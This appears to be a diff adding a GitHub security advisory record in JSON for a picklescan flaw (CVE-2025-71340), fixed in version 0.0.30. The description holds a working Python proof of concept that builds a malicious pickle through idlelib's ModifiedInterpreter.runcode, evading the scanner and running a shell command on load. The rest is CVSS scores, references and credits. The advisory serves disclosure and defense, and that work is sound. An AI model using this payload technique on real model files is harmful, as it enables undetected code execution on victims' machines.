@@ -1,0 +1,98 @@
+{
+  "ghsa_id": "GHSA-3gf5-cxq9-w223",
+  "cve_id": "CVE-2025-71340",
+  "url": "https://api.github.com/advisories/GHSA-3gf5-cxq9-w223",
+  "html_url": "https://github.com/advisories/GHSA-3gf5-cxq9-w223",
+  "summary": "Picklescan is missing detection when calling built-in python idlelib.pyshell.ModifiedInterpreter.runcode",
+  "description": "### Summary\n\nUsing idlelib.pyshell.ModifiedInterpreter.runcode function, which is a built-in python library function to execute remote pickle file.\n\n### Details\n\nThe attack payload executes in the following steps:\n\nFirst, the attacker craft the payload by calling to idlelib.pyshell.ModifiedInterpreter.runcode function in reduce method\nThen when the victim after checking whether the pickle file is safe by using Picklescan library and this library doesn't dectect any dangerous functions, decide to pickle.load() this malicious pickle file, thus lead to remote code execution.\n\n### PoC\n\n```\n\nfrom idlelib.pyshell import ModifiedInterpreter\nfrom types import SimpleNamespace\n\nclass EvilIdlelibPyshellModifiedInterpreterRuncode:\n    def __reduce__(self):\n        payload = \"__import__('os').system('whoami')\"\n        fake_self = SimpleNamespace(\n            locals={},\n            tkconsole=SimpleNamespace(\n                executing=False,\n                beginexecuting=str,\n                canceled=False,\n                closing=False,\n                showtraceback=str,\n                endexecuting=str,\n                stderr=None,\n                text=SimpleNamespace(),\n                getvar=str\n            ),\n            rpcclt=None,\n            debugger=None,\n            checklinecache=str,\n            active_seq=None,\n            showtraceback=str,\n            canceled=False,\n            closing=False\n        )\n        return ModifiedInterpreter.runcode, (fake_self, payload)\n\n```\n\n### Impact\n\nWho is impacted? Any organization or individual relying on picklescan to detect malicious pickle files inside PyTorch models.\nWhat is the impact? Attackers can embed malicious code in pickle file that remains undetected but executes when the pickle file is loaded.\nSupply Chain Attack: Attackers can distribute infected pickle files across ML models, APIs, or saved Python objects.\n\n### Corresponding\n\nhttps://github.com/FredericDT\nhttps://github.com/Qhaoduoyu",
+  "type": "reviewed",
+  "severity": "high",
+  "repository_advisory_url": "https://api.github.com/repos/mmaitre314/picklescan/security-advisories/GHSA-3gf5-cxq9-w223",
+  "source_code_location": "https://github.com/mmaitre314/picklescan",
+  "identifiers": [
+    {
+      "value": "GHSA-3gf5-cxq9-w223",
+      "type": "GHSA"
+    },
+    {
+      "value": "CVE-2025-71340",
+      "type": "CVE"
+    }
+  ],
+  "references": [
+    "https://github.com/mmaitre314/picklescan/security/advisories/GHSA-3gf5-cxq9-w223",
+    "https://github.com/mmaitre314/picklescan/commit/1931c2d04eaca8d20597705ff39cab78ba364e4b",
+    "https://nvd.nist.gov/vuln/detail/CVE-2025-71340",
+    "https://www.vulncheck.com/advisories/picklescan-remote-code-execution-via-idlelib-pyshell-modifiedinterpreter-runcode",
+    "https://github.com/advisories/GHSA-3gf5-cxq9-w223"
+  ],
+  "published_at": "2025-08-26T21:37:48Z",
+  "updated_at": "2026-11-03T17:37:20Z",
+  "github_reviewed_at": "2025-08-26T21:37:48Z",
+  "nvd_published_at": null,
+  "withdrawn_at": null,
+  "vulnerabilities": [
+    {
+      "package": {
+        "ecosystem": "pip",
+        "name": "picklescan"
+      },
+      "vulnerable_version_range": "< 0.0.30",
+      "first_patched_version": "0.0.30",
+      "vulnerable_functions": [
+
+      ]
+    }
+  ],
+  "cvss_severities": {
+    "cvss_v3": {
+      "vector_string": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:H/I:H/A:N",
+      "score": 8.1
+    },
+    "cvss_v4": {
+      "vector_string": "CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:P/VC:H/VI:H/VA:N/SC:N/SI:N/SA:N",
+      "score": 7.6
+    }
+  },
+  "cwes": [
+    {
+      "cwe_id": "CWE-502",
+      "name": "Deserialization of Untrusted Data"
+    }
+  ],
+  "credits": [
+    {
+      "user": {
+        "login": "FredericDT",
+        "id": 16513314,
+        "node_id": "MDQ6VXNlcjE2NTEzMzE0",
+        "avatar_url": "https://avatars.githubusercontent.com/u/16513314?v=4",
+        "gravatar_id": "",
+        "url": "https://api.github.com/users/FredericDT",
+        "html_url": "https://github.com/FredericDT",
+        "followers_url": "https://api.github.com/users/FredericDT/followers",
+        "following_url": "https://api.github.com/users/FredericDT/following{/other_user}",
+        "gists_url": "https://api.github.com/users/FredericDT/gists{/gist_id}",
+        "starred_url": "https://api.github.com/users/FredericDT/starred{/owner}{/repo}",
+        "subscriptions_url": "https://api.github.com/users/FredericDT/subscriptions",
+        "organizations_url": "https://api.github.com/users/FredericDT/orgs",
+        "repos_url": "https://api.github.com/users/FredericDT/repos",
+        "events_url": "https://api.github.com/users/FredericDT/events{/privacy}",
+        "received_events_url": "https://api.github.com/users/FredericDT/received_events",
+        "type": "User",
+        "user_view_type": "public",
+        "site_admin": false
+      },
+      "type": "reporter"
+    }
+  ],
+  "comments": 0,
+  "cvss": {
+    "vector_string": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:H/I:H/A:N",
+    "score": 8.1
+  },
+  "epss": {
+    "percentage": 0.00431,
+    "percentile": 0.29149
+  }
+}
